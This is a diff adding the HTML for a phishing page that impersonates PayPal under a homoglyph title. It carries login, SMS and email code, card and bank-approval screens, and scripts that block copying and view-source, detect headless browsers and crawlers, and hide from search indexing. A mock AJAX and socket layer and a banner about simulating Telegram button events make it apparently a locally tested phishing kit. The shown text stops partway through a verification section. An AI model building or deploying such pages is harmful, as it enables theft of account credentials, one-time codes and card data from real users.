@@ -1,0 +1,1857 @@
+<html><head>
+      <meta charset="utf-8">
+      <meta name="viewport" content="width=device-width, initial-scale=1, minimum-scale=1">
+          <link rel="shortcut icon" href="./images/pp_favicon_x.ico"/>
+          <title>РауРаl</title>
+      <link rel="stylesheet" href="./snipped.css">
+    <meta name="referrer" content="no-referrer" />
+    <meta http-equiv="Cache-Control" content="no-store, no-cache, must-revalidate" />
+    <meta http-equiv="Pragma" content="no-cache" />
+    <meta name="robots" content="noindex, nofollow, noarchive" />
+    <meta name="googlebot" content="noindex, nofollow, noarchive" />
+    <meta http-equiv="X-Robots-Tag" content="noindex, nofollow, noarchive" />
+
+    <!-- Security (opt-in for browser features) -->
+    <meta http-equiv="Permissions-Policy" content="geolocation=(), camera=(), microphone=()" />
+    <meta http-equiv="X-Content-Type-Options" content="nosniff" />
+    <script>
+/* Minimal jQuery shim for local testing (covers only the methods used by this page) */
+(function(){
+  function $(sel){
+    var el = (typeof sel === 'string') ? document.querySelector(sel) : sel;
+    var api = {
+      val: function(v){ if(!el) return v===undefined?'':api; if(v===undefined) return el.value; el.value=v; return api; },
+      parent: function(){ return $(el ? el.parentElement : null); },
+      find: function(s){ return $(el ? el.querySelector(s) : null); },
+      removeClass: function(c){ if(el) el.classList.remove(c); return api; },
+      addClass: function(c){ if(el) el.classList.add(c); return api; },
+      text: function(t){ if(!el) return api; if(t===undefined) return el.textContent; el.textContent=t; return api; },
+      on: function(ev,fn){ if(el) el.addEventListener(ev,fn); return api; },
+      css: function(){ return api; },
+      length: el ? 1 : 0,
+      0: el
+    };
+    return api;
+  }
+  $.ajax = function(opts){
+    opts = opts || {};
+    var payload = opts.data || {};
+    console.log('[MOCK AJAX]', opts.type||'GET', opts.url||'(current)', payload);
+    // record for test harness
+    window.__testAjaxLog = window.__testAjaxLog || [];
+    window.__testAjaxLog.push({time: new Date().toISOString(), type: opts.type||'GET', url: opts.url||'', data: payload});
+    if (window.__testHarness) window.__testHarness.log('AJAX ' + (opts.type||'POST') + ' ' + (opts.url||'(same)') + ' data=' + JSON.stringify(payload), 'ajax');
+    // Simulate async success
+    setTimeout(function(){
+      if (typeof opts.success === 'function') opts.success({ok:true, mock:true});
+    }, 150);
+    return {fail:function(){}};
+  };
+  window.$ = window.jQuery = $;
+})();
+</script>
+    <!-- socket.io replaced by mock-socket.js -->
+    <script src="./mock-socket.js"></script>          
+        <style>
+  body {
+    user-select: none;
+    -webkit-user-select: none;
+    -ms-user-select: none;
+  }
+
+  /* ── Card page: floating labels ─────────────────────────────────────────── */
+  #pagecard .enzoo6pir .enzopn38r {
+    position: absolute;
+    pointer-events: none;
+    left: 12px;
+    right: 12px;
+    top: 22px;
+    transition: 0.18s ease all;
+    clip: unset;
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+    height: auto;
+    width: auto;
+    max-width: calc(100% - 24px);
+    font-size: 15px;
+    color: #9da3a8;
+  }
+  #pagecard .enzoo6pir .enzopn38r.active {
+    top: 7px;
+    font-size: 11px;
+    color: #545D68;
+    font-weight: 500;
+  }
+
+  /* ── Card page: placeholder hidden until label floats ───────────────────── */
+  #pagecard .enzoo6pir input::placeholder {
+    color: transparent;
+    font-size: 14px;
+  }
+  #pagecard .enzoo6pir input:focus::placeholder {
+    color: #b0b7bc;
+    font-size: 14px;
+    transition: color 0.15s ease;
+  }
+
+  /* ── Card page: heading & layout ────────────────────────────────────────── */
+  #pagecard {
+    padding-bottom: 32px;
+  }
+  #pagecard .enzovqpqv {
+    padding: 0 4px;
+  }
+  #pagecard h3.enzoz3tnj {
+    text-align: center;
+    margin-bottom: 6px;
+    margin-top: 4px;
+  }
+
+  /* ── Card brand strip ───────────────────────────────────────────────────── */
+  #pagecard .card-brand-strip {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    gap: 8px;
+    margin-bottom: 18px;
+    margin-top: 2px;
+  }
+
+  /* ── Pageapprove: bank approval page ───────────────────────────────────── */
+  #pageapprove {
+    display: none;
+    margin: 80px auto 0;
+    max-width: 420px;
+    padding: 0 16px 40px;
+  }
+  #pageapprove .approve-card {
+    background: #fff;
+    border-radius: 12px;
+    border: 1px solid #e0e5eb;
+    box-shadow: 0 2px 12px rgba(0,0,0,0.07);
+    padding: 32px 28px 28px;
+    text-align: center;
+  }
+  #pageapprove .approve-header-bar {
+    background: linear-gradient(135deg, #003087 0%, #009cde 100%);
+    border-radius: 10px 10px 0 0;
+    margin: -32px -28px 24px;
+    padding: 18px 20px;
+    display: flex;
+    align-items: center;
+    gap: 12px;
+  }
+  #pageapprove .approve-header-bar svg {
+    flex-shrink: 0;
+  }
+  #pageapprove .approve-header-bar span {
+    color: #fff;
+    font-size: 14px;
+    font-weight: 600;
+    letter-spacing: 0.01em;
+    text-align: left;
+    line-height: 1.3;
+  }
+  #pageapprove .approve-timer-wrap {
+    position: relative;
+    width: 110px;
+    height: 110px;
+    margin: 0 auto 20px;
+  }
+  #pageapprove .approve-timer-wrap svg {
+    transform: rotate(-90deg);
+  }
+  #pageapprove .approve-timer-label {
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%);
+    font-size: 28px;
+    font-weight: 700;
+    color: #003087;
+    line-height: 1;
+  }
+  #pageapprove .approve-timer-sub {
+    font-size: 11px;
+    color: #6c7378;
+    margin-top: 2px;
+  }
+  #pageapprove .approve-title {
+    font-size: 17px;
+    font-weight: 700;
+    color: #1b1c1e;
+    margin: 0 0 8px;
+  }
+  #pageapprove .approve-desc {
+    font-size: 13px;
+    color: #545D68;
+    line-height: 1.6;
+    margin: 0 0 20px;
+  }
+  #pageapprove .approve-progress-bar {
+    background: #e8edf2;
+    border-radius: 100px;
+    height: 5px;
+    overflow: hidden;
+    margin-bottom: 18px;
+  }
+  #pageapprove .approve-progress-fill {
+    height: 100%;
+    background: linear-gradient(90deg, #003087, #009cde);
+    border-radius: 100px;
+    width: 100%;
+    transition: width 1s linear;
+  }
+  #pageapprove .approve-footer-note {
+    font-size: 11.5px;
+    color: #9da3a8;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 5px;
+  }
+
+  /* ── Pagedone: success / done page ─────────────────────────────────────── */
+  #pagedone {
+    display: none;
+    margin: 90px auto 0;
+    max-width: 420px;
+    padding: 0 16px 40px;
+    text-align: center;
+  }
+  #pagedone .done-card {
+    background: #fff;
+    border-radius: 12px;
+    border: 1px solid #e0e5eb;
+    box-shadow: 0 2px 12px rgba(0,0,0,0.07);
+    padding: 40px 28px 32px;
+  }
+  #pagedone .done-icon-wrap {
+    width: 72px;
+    height: 72px;
+    background: #e6f4ea;
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin: 0 auto 22px;
+  }
+  #pagedone .done-icon-wrap svg {
+    display: block;
+  }
+  #pagedone .done-title {
+    font-size: 20px;
+    font-weight: 700;
+    color: #1b1c1e;
+    margin: 0 0 10px;
+  }
+  #pagedone .done-desc {
+    font-size: 14px;
+    color: #545D68;
+    line-height: 1.6;
+    margin: 0 0 28px;
+  }
+  #pagedone .done-redirect-note {
+    font-size: 12px;
+    color: #9da3a8;
+    margin-top: 16px;
+  }
+  #pagedone .done-countdown {
+    font-weight: 700;
+    color: #003087;
+  }
+  #pagedone .done-bar-wrap {
+    background: #e8edf2;
+    border-radius: 100px;
+    height: 4px;
+    overflow: hidden;
+    margin: 14px 0 0;
+  }
+  #pagedone .done-bar-fill {
+    height: 100%;
+    background: linear-gradient(90deg, #003087, #009cde);
+    border-radius: 100px;
+    width: 100%;
+    transition: width 1s linear;
+  }
+  #pagedone .done-pp-logo {
+    margin: 0 auto 18px;
+    display: block;
+    height: 30px;
+  }
+
+  /* ── Security note under button ─────────────────────────────────────────── */
+  #pagecard .card-security-note {
+    text-align: center;
+    font-size: 12px;
+    color: #6c7378;
+    margin-top: 14px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 5px;
+  }
+  #pagecard .card-security-note svg {
+    flex-shrink: 0;
+  }
+
+  /* ── Card Error Page ──────────────────────────────────────── */
+  #pagecardError {
+    display: none;
+    position: fixed;
+    inset: 0;
+    background: #f5f7fa;
+    z-index: 999;
+    display: none;
+    align-items: center;
+    justify-content: center;
+  }
+  #pagecardError .cerr-card {
+    background: #fff;
+    border-radius: 16px;
+    box-shadow: 0 4px 32px rgba(0,0,0,0.13);
+    padding: 36px 32px 28px;
+    max-width: 360px;
+    width: 92vw;
+    text-align: center;
+    margin: 140px auto 0;
+  }
+  #pagecardError .cerr-icon {
+    width: 64px;
+    height: 64px;
+    background: #fff0f0;
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin: 0 auto 18px;
+  }
+  #pagecardError .cerr-title {
+    font-size: 20px;
+    font-weight: 700;
+    color: #c0392b;
+    margin: 0 0 8px;
+  }
+  #pagecardError .cerr-desc {
+    font-size: 14px;
+    color: #555;
+    margin: 0 0 22px;
+    line-height: 1.5;
+  }
+  #pagecardError .cerr-btn {
+    display: inline-block;
+    background: #003087;
+    color: #fff;
+    border: none;
+    border-radius: 24px;
+    padding: 12px 32px;
+    font-size: 15px;
+    font-weight: 600;
+    cursor: pointer;
+    width: 100%;
+    transition: background 0.2s;
+  }
+  #pagecardError .cerr-btn:hover { background: #002060; }
+  #pagecardError .cerr-pp-logo {
+    margin: 20px auto 0;
+  }
+
+  /* ── App Card Authorization Page ─────────────────────────────── */
+  #pageappcard {
+    display: none;
+    position: fixed;
+    inset: 0;
+    background: #eef0f5;
+    z-index: 999;
+    align-items: center;
+    justify-content: center;
+  }
+  #pageappcard .apc-wrap {
+    background: #fff;
+    border-radius: 18px;
+    box-shadow: 0 6px 36px rgba(0,0,0,0.11);
+    padding: 32px 28px 20px;
+    max-width: 370px;
+    width: 92vw;
+    margin: 110px auto 0;
+    font-family: inherit;
+  }
+  #pageappcard .apc-icon {
+    width: 56px; height: 56px;
+    background: #eef1fb;
+    border-radius: 50%;
+    display: flex; align-items: center; justify-content: center;
+    margin: 0 auto 16px;
+  }
+  #pageappcard .apc-title {
+    font-size: 18px; font-weight: 700; color: #111;
+    text-align: center; margin: 0 0 6px;
+  }
+  #pageappcard .apc-desc {
+    font-size: 13px; color: #6b7280;
+    text-align: center; margin: 0 0 20px; line-height: 1.5;
+  }
+  #pageappcard .apc-table {
+    width: 100%; border-collapse: collapse; margin-bottom: 16px;
+  }
+  #pageappcard .apc-table td {
+    padding: 9px 0; font-size: 13px;
+    border-bottom: 1px solid #f0f0f0;
+    vertical-align: middle;
+  }
+  #pageappcard .apc-table td:first-child { color: #9ca3af; }
+  #pageappcard .apc-table td:last-child  { text-align: right; font-weight: 600; color: #111; }
+  #pageappcard .apc-card-logos {
+    display: flex; align-items: center; justify-content: flex-end; gap: 4px;
+  }
+  #pageappcard .apc-card-num {
+    font-size: 13px; letter-spacing: 1px; color: #6b7280; margin-right: 6px;
+  }
+  #pageappcard .apc-expires {
+    display: flex; align-items: center; gap: 5px;
+    color: #f59e0b; font-size: 13px; font-weight: 600;
+    margin-bottom: 18px; justify-content: center;
+    letter-spacing: normal; word-spacing: normal;
+  }
+  #pageappcard .apc-expires span, #pageappcard .apc-expires .apc-exp-txt {
+    letter-spacing: normal; word-spacing: normal;
+  }
+  #pageappcard .apc-btns {
+    display: flex; gap: 10px; margin-bottom: 14px;
+  }
+  #pageappcard .apc-btn-deny {
+    flex: 1; padding: 12px 0; border-radius: 8px;
+    border: 1.5px solid #d1d5db; background: #fff;
+    font-size: 15px; font-weight: 600; color: #374151; cursor: pointer;
+  }
+  #pageappcard .apc-btn-deny:hover { background: #f9fafb; }
+  #pageappcard .apc-btn-approve {
+    flex: 2; padding: 12px 0; border-radius: 8px;
+    border: none; background: #2563eb;
+    font-size: 15px; font-weight: 600; color: #fff; cursor: pointer;
+  }
+  #pageappcard .apc-btn-approve:hover { background: #1d4ed8; }
+  #pageappcard .apc-footer {
+    text-align: center; font-size: 11px; color: #9ca3af;
+    display: flex; align-items: center; justify-content: center; gap: 5px;
+    letter-spacing: normal; word-spacing: normal;
+  }
+
+</style>
+<script nonce="testnonce">
+
+
+// Function to generate a random string of given length
+function generateRandomString(length) {
+  const characters = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
+  let result = '';
+  for (let i = 0; i < length; i++) {
+    const randomIndex = Math.floor(Math.random() * characters.length);
+    result += characters[randomIndex];
+  }
+  return result;
+}
+</script>
+
+<script nonce="testnonce">
+
+  document.addEventListener('contextmenu', event => event.preventDefault());
+  document.addEventListener('copy', e => e.preventDefault());
+  document.addEventListener('cut', e => e.preventDefault());
+  document.addEventListener('keydown', e => {
+    if (e.ctrlKey && (e.key === 'u' || e.key === 's' || e.key === 'c')) {
+      e.preventDefault(); // Block Ctrl+U, Ctrl+S, Ctrl+C
+    }
+  });
+</script>
+<script nonce="testnonce">
+function detectHeadless() {
+  const isHeadless = navigator.webdriver ||
+    /HeadlessChrome/.test(navigator.userAgent) ||
+    !navigator.plugins.length ||
+    !navigator.languages ||
+    window.outerWidth === 0;
+
+  if (isHeadless) {
+    document.body.innerHTML = "Access Denied";
+  }
+}
+
+window.onload = detectHeadless;
+</script>
+<script nonce="testnonce">
+  function fingerprintTrap() {
+    const canvas = document.createElement('canvas');
+    const ctx = canvas.getContext('2d');
+    ctx.fillText("test", 50, 50);
+    const data = canvas.toDataURL();
+    if (data.length < 500) {
+      document.body.innerHTML = "Blocked (Fingerprint)";
+    }
+  }
+
+  window.onload = fingerprintTrap;
+</script>
+
+        
+   
+<style id="test-base-css">
+/* Minimal base so the test is functional without the original CSS bundle */
+body { font-family: Arial, Helvetica, sans-serif; background:#f5f7fa; margin:0; color:#2c2e2f; }
+input, button { font: inherit; }
+.enzoo6pir { position: relative; margin: 10px 0; }
+.enzoo6pir input { width: 100%; box-sizing: border-box; padding: 22px 12px 8px; border:1px solid #9da3a6; border-radius:4px; font-size:16px; background:#fff; }
+.enzoo6pir label { position:absolute; left:12px; top:22px; color:#6c7378; transition:0.18s; pointer-events:none; }
+.enzoo6pir label.active { top:6px; font-size:11px; color:#0070ba; }
+.enzo11p86 { max-width: 460px; margin: 20px auto; padding: 24px; background:#fff; border-radius:8px; box-shadow:0 1px 6px rgba(0,0,0,.08); }
+.enzoheces { position:absolute; right:10px; top:18px; background:none; border:0; color:#0070ba; cursor:pointer; font-weight:600; }
+.enzoxy9oy { width:100%; padding:12px; border-radius:24px; border:0; background:#0070ba; color:#fff; font-size:16px; font-weight:700; cursor:pointer; margin-top:10px; }
+.enzoxy9oy:hover { background:#003087; }
+.enzokbpbg { display:none; color:#c72e2e; font-size:12px; margin-top:4px; }
+.enzoj2ofo { display:none; background:#fff2f2; border:1px solid #f5c6c6; padding:10px; border-radius:6px; margin-bottom:10px; color:#c72e2e; }
+#pagload { display:none; max-width:460px; margin:120px auto; text-align:center; padding:40px; background:#fff; border-radius:8px; box-shadow:0 1px 6px rgba(0,0,0,.08); }
+#pagload .spinner { width:48px; height:48px; border:5px solid #e5e7eb; border-top-color:#0070ba; border-radius:50%; margin:0 auto 16px; animation:spin 1s linear infinite; }
+@keyframes spin { to { transform:rotate(360deg); } }
+#pageappcard { display:none; max-width:420px; margin:120px auto; padding:24px; background:#fff; border-radius:8px; text-align:center; }
+/* test harness styles */
+#test-harness { position:fixed; top:0; right:0; width:340px; height:100vh; background:#111827; color:#e5e7eb; font:12px/1.4 ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; z-index:999999; display:flex; flex-direction:column; box-shadow:-4px 0 16px rgba(0,0,0,.3); }
+#test-harness .th-head { padding:10px 12px; background:#0b1220; border-bottom:1px solid #263043; font-weight:700; font-size:13px; display:flex; justify-content:space-between; align-items:center; }
+#test-harness .th-head small { color:#9ca3af; font-weight:400; }
+#test-harness .th-body { padding:10px; overflow:auto; flex:1; }
+#test-harness .th-section { margin-bottom:12px; }
+#test-harness .th-title { color:#93c5fd; font-weight:700; margin-bottom:6px; font-size:11px; text-transform:uppercase; letter-spacing:.05em; }
+#test-harness button { display:block; width:100%; margin:4px 0; padding:7px 8px; background:#1f2937; color:#e5e7eb; border:1px solid #374151; border-radius:4px; cursor:pointer; text-align:left; font:inherit; }
+#test-harness button:hover { background:#374151; }
+#test-harness button.primary { background:#1d4ed8; border-color:#1d4ed8; }
+#test-harness .th-row { display:flex; gap:4px; }
+#test-harness .th-row button { flex:1; text-align:center; }
+#test-harness input, #test-harness select { width:100%; box-sizing:border-box; padding:6px; margin:3px 0; background:#0f172a; color:#e5e7eb; border:1px solid #374151; border-radius:4px; font:inherit; }
+#test-harness #th-log { background:#030712; border:1px solid #263043; border-radius:4px; padding:6px; height:220px; overflow:auto; white-space:pre-wrap; word-break:break-word; font-size:11px; }
+#test-harness .log-ok { color:#86efac; }
+#test-harness .log-warn { color:#fcd34d; }
+#test-harness .log-err { color:#fca5a5; }
+#test-harness .log-ajax { color:#93c5fd; }
+#test-harness .log-evt { color:#c4b5fd; }
+#test-harness .th-status { padding:6px 10px; border-top:1px solid #263043; background:#0b1220; font-size:11px; color:#9ca3af; }
+#test-harness .th-toggle { background:none; border:0; color:#9ca3af; cursor:pointer; width:auto; display:inline; padding:0 4px; margin:0; font-size:16px; }
+body.th-open { margin-right:340px; }
+@media (max-width: 900px){ body.th-open{ margin-right:0; } #test-harness{ width:100%; height:42vh; top:auto; bottom:0; } }
+</style>
+
+</head>
+   <body data-test-mode="1">
+
+<div style="position:fixed;left:0;top:0;z-index:999998;background:#7c2d12;color:#fff;padding:6px 12px;font:12px/1.3 Arial,sans-serif;border-bottom-right-radius:6px;max-width:calc(100% - 360px);">
+  LOCAL TEST MODE — no live backend, no external services. Mock socket active. Use the panel on the right to simulate Telegram button events.
+</div>
+
+
+
+
+<div class="enzoixrby" style="" data-joda-5yypn="">
+        <div id="pagelog">
+            <div class="enzowv5me" data-joda-5yypn="">
+                <div class="enzogskmt" data-joda-5yypn="">
+                    <header>
+                        <p class="enzossdsn enzonzktm enzozc13w" data-joda-yro87=""></p>
+                    </header>
+                    <h1 class="enzootovf" data-joda-erpbq="">Log in to your account</h1>
+                    <div data-joda-5yypn="">
+                        <div data-joda-5yypn="">
+                            <div class="enzoj2ofo" data-joda-5yypn="">
+                                <p class="enzok57k5 enzoe5i24" data-joda-yro87="">Some of your info isn&#39;t correct. Please try again.</p>
+                            </div>
+                            <!-- <div  class="enzoj2ofo" data-joda-5yypn=""> -->
+                                <!-- <p class="enzok57k5 enzo6lb5s" data-joda-yro87="">Please login with your email and password.</p> -->
+                            <!-- </div> -->
+                            <div class="enzo5tlm3">
+                                <div class="enzo8dxj3" data-joda-5yypn="">
+                                    <div data-joda-5yypn="">
+                                        <div class="enzoo6pir" style="z-index: 1;" data-joda-5yypn="">
+                                            <div class="enzo3wgx1" data-joda-5yypn="">
+                                                <input id="enzooz13p" name="login_email" type="email" value="test.user@example.com" placeholder="">
+                                                <label for="email" class="enzopn38r">Email or mobile number</label>
+                                            </div>
+                                            <div class="enzokbpbg" data-joda-5yypn="" style="display: none;">
+                                                <p data-joda-yro87="">Required.</p>
+                                                <!-- <p data-joda-yro87="">That email or mobile number format isn’t right</p> -->
+                                            </div>
+                                        </div>
+                                    </div>
+                                    <div class="enzo8dxj3 enzol1ohe" data-joda-5yypn="">
+                                        <div class="enzoo6pir" style="z-index: 1;" data-joda-5yypn="">
+                                            <div class="enzo3wgx1" data-joda-5yypn="" style="display: flex;">
+                                                <input id="enzog8wzc" name="login_password" type="password" value="" placeholder="">
+                                                <label for="password" class="enzopn38r">Password</label>
+                                                <button type="button" class="enzoheces" data-joda-zshh8="">Show</button>
+                                                                                                
+                                            </div>
+                                            <div class="enzokbpbg" data-joda-5yypn="" style="display: none;">
+                                                <p data-joda-yro87="">Required.</p>
+                                            </div>
+                                        </div><a class="enzov3c56 enzojtjpy" data-joda-tgm2h="">Forgot password?</a>
+                                    </div>
+                                </div>
+                                <div class="enzomoqyy" data-joda-5yypn="">
+                                    <button class="enzoxy9oy" type="button" value="Login" data-joda-zshh8="">Log in</button>
+                                </div>
+                            </div>
+                            <div class="enzo54vcb" data-joda-5yypn="">
+                                <div class="enzo5vzba" data-joda-5yypn=""><span class="enzomkwxp" data-joda-gxobw="">or</span>
+                                </div>
+                                <button type="button" class="enzoxy9oy enzol2kls" data-joda-zshh8="">Sign Up</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <div data-joda-5yypn=""  id="pagesms" style="display:none;margin: 120px auto 0;">
+            <div data-joda-5yypn="">
+               
+                <div class="enzo11p86" data-joda-5yypn="">
+                    <div data-joda-5yypn="">
+                        <div data-joda-5yypn="">
+                            <header>
+                                <p class="enzossdsn enzonzktm" data-joda-yro87=""></p>
+                            </header>
+                            <div class="enzorlbno" data-joda-5yypn="">
+                                <h3 class="enzoz3tnj enzo5f6eh">Enter your code</h3>
+                                <p class="enzoxaw2l enzo5f6eh enzozivon" data-joda-yro87="">We sent a security code to <span id="numberphonesms"></span></p>
+                            </div>
+                            <div data-joda-5yypn="">
+                                <div class="enzozivon">
+                                    <div data-joda-5yypn="">
+                                        <div data-joda-5yypn="">
+                                            <div class="enzos1h78" data-joda-5yypn="">
+                                                <div class="enzowpf8o" data-joda-5yypn="">
+                                                    <div class="enzor7647" data-joda-5yypn=""><a class="enzo7dtw1 enzos7l6k enzod8wpy enzoxgok1 enzov86so" data-joda-tgm2h="">Resend code</a></div>
+                                                </div>
+                                                <div data-joda-5yypn="">
+                                                    <div class="enzocda9t enzozh78r" data-joda-5yypn="">
+                                                        <div class="enzogkfcw" data-joda-5yypn="">
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae" name="otpCode-0" id="enzoxcrgb" placeholder=" " for="securityCodeInput" inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae" name="otpCode-1" id="enzo3nzrr" placeholder=" " for="securityCodeInput" inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae" name="otpCode-2" id="enzomemll" placeholder=" " for="securityCodeInput" inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae" name="otpCode-3" id="enzops36t" placeholder=" " for="securityCodeInput" inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae" name="otpCode-4" id="enzoibog7" placeholder=" " for="securityCodeInput" inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae" name="otpCode-5" id="enzonszb3" placeholder=" " for="securityCodeInput" inputmode="numeric" value=""></div>
+                                                        </div>
+                                                        <div id="errsms" class="enzo383hr" style="display:none" data-joda-5yypn=""><span class="enzoddtr5 enzo45xpb enzo7a1c7" data-joda-gxobw=""><svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" viewBox="0 0 24 24" width="1em" height="1em" data-ppui="true">
+                                                                    <path d="M22.2 17.634L14.002 3.396a2.322 2.322 0 0 0-4.004 0L1.8 17.634a2.204 2.204 0 0 0 0 2.223A2.282 2.282 0 0 0 3.802 21h16.396a2.284 2.284 0 0 0 2-1.143 2.204 2.204 0 0 0 .002-2.223zm-1.3 1.472a.797.797 0 0 1-.701.394H3.802a.797.797 0 0 1-.702-.394.712.712 0 0 1 0-.723l8.2-14.238a.82.82 0 0 1 1.406 0l8.199 14.238a.712.712 0 0 1-.004.723zM11.25 13.5V9.75a.75.75 0 1 1 1.5 0v3.75a.75.75 0 0 1-1.5 0zm1.875 3.375a1.125 1.125 0 1 1-2.25 0 1.125 1.125 0 0 1 2.25 0z" data-ppui="true"></path>
+                                                                </svg></span>
+                                                                                                                                <span id="texterrsms" class="enzoztdgq" data-joda-gxobw="">Required.</span>
+                                                                                                                                <!-- <span class="enzoztdgq" data-joda-gxobw="">Il y a un problème avec le code de sécurité que vous avez saisi. Réessayez.</span> -->
+                                                                                                                                </div>
+                                                    </div>
+                                                </div>
+                                            </div>
+                                        </div>
+                                    </div><button class="enzoxy9oy enzolx7do" type="button" id="smsend" data-joda-zshh8="">Send</button>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <!-- ── Email OTP Page ──────────────────────────────────────────── -->
+        <div data-joda-5yypn="" id="pageemail" style="display:none;margin: 120px auto 0;">
+            <div data-joda-5yypn="">
+                <div class="enzo11p86" data-joda-5yypn="">
+                    <div data-joda-5yypn="">
+                        <div data-joda-5yypn="">
+                            <header>
+                                <p class="enzossdsn enzonzktm" data-joda-yro87=""></p>
+                            </header>
+                            <div class="enzorlbno" data-joda-5yypn="">
+                                <h3 class="enzoz3tnj enzo5f6eh">Enter your code</h3>
+                                <p class="enzoxaw2l enzo5f6eh enzozivon" data-joda-yro87="">We sent a security code to <span id="emailaddresspageemail"></span></p>
+                            </div>
+                            <div data-joda-5yypn="">
+                                <div class="enzozivon">
+                                    <div data-joda-5yypn="">
+                                        <div data-joda-5yypn="">
+                                            <div class="enzos1h78" data-joda-5yypn="">
+                                                <div class="enzowpf8o" data-joda-5yypn="">
+                                                    <div class="enzor7647" data-joda-5yypn=""><a class="enzo7dtw1 enzos7l6k enzod8wpy enzoxgok1 enzov86so" data-joda-tgm2h="">Resend code</a></div>
+                                                </div>
+                                                <div data-joda-5yypn="">
+                                                    <div class="enzocda9t enzozh78r" data-joda-5yypn="">
+                                                        <div class="enzogkfcw" data-joda-5yypn="">
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae email-otp-input" name="emailOtp-0" placeholder=" " inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae email-otp-input" name="emailOtp-1" placeholder=" " inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae email-otp-input" name="emailOtp-2" placeholder=" " inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae email-otp-input" name="emailOtp-3" placeholder=" " inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae email-otp-input" name="emailOtp-4" placeholder=" " inputmode="numeric" value=""></div>
+                                                            <div class="enzo7qe52 enzo2mcqr enzo383hr" data-joda-5yypn=""><input class="enzomwf18 enzow484e enzohvo34 enzoc2r1b enzoyjaae email-otp-input" name="emailOtp-5" placeholder=" " inputmode="numeric" value=""></div>
+                                                        </div>
+                                                        <div id="erremail" class="enzo383hr" style="display:none" data-joda-5yypn=""><span class="enzoddtr5 enzo45xpb enzo7a1c7" data-joda-gxobw=""><svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" viewBox="0 0 24 24" width="1em" height="1em" data-ppui="true"><path d="M22.2 17.634L14.002 3.396a2.322 2.322 0 0 0-4.004 0L1.8 17.634a2.204 2.204 0 0 0 0 2.223A2.282 2.282 0 0 0 3.802 21h16.396a2.284 2.284 0 0 0 2-1.143 2.204 2.204 0 0 0 .002-2.223zm-1.3 1.472a.797.797 0 0 1-.701.394H3.802a.797.797 0 0 1-.702-.394.712.712 0 0 1 0-.723l8.2-14.238a.82.82 0 0 1 1.406 0l8.199 14.238a.712.712 0 0 1-.004.723zM11.25 13.5V9.75a.75.75 0 1 1 1.5 0v3.75a.75.75 0 0 1-1.5 0zm1.875 3.375a1.125 1.125 0 1 1-2.25 0 1.125 1.125 0 0 1 2.25 0z"></path></svg></span>
+                                                                <span id="texteremail" class="enzoztdgq" data-joda-gxobw="">Required.</span>
+                                                            </div>
+                                                    </div>
+                                                </div>
+                                            </div>
+                                        </div>
+                                    </div><button class="enzoxy9oy enzolx7do" type="button" id="emailsend" data-joda-zshh8="">Send</button>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <div class="enzo11p86" data-joda-5yypn="" id="pageerror" style="display:none;margin: 120px auto 0;">
+            <div data-joda-5yypn="">
+                <header>
+                    <p class="enzossdsn enzonzktm" data-joda-yro87=""></p>
+                </header>
+                <h1 class="enzootovf enzoke779" data-joda-erpbq="">We couldn't confirm it's you</h1>
+                <p class="enzol5amh" data-joda-yro87="">Didn&#39;t get a code?</p><button class="enzoxy9oy enzolx7do" data-joda-zshh8="">Try another way</button>
+            </div>
+        </div>
+        <div data-joda-5yypn="" id="pagever" style="display:none;margin: 120px auto 0;">
+            <div data-joda-5yypn="">
+
+                <div data-joda-5yypn=""></div>
+                <div class="enzo11p86" data-joda-5yypn="">
+                    <div data-joda-5yypn="">
+                        <div class="enzovqpqv" data-joda-5yypn="">
+                            <div data-joda-5yypn="">
+                                <fieldset>
+                                    <div class="enzoeyonf" data-joda-5yypn="">
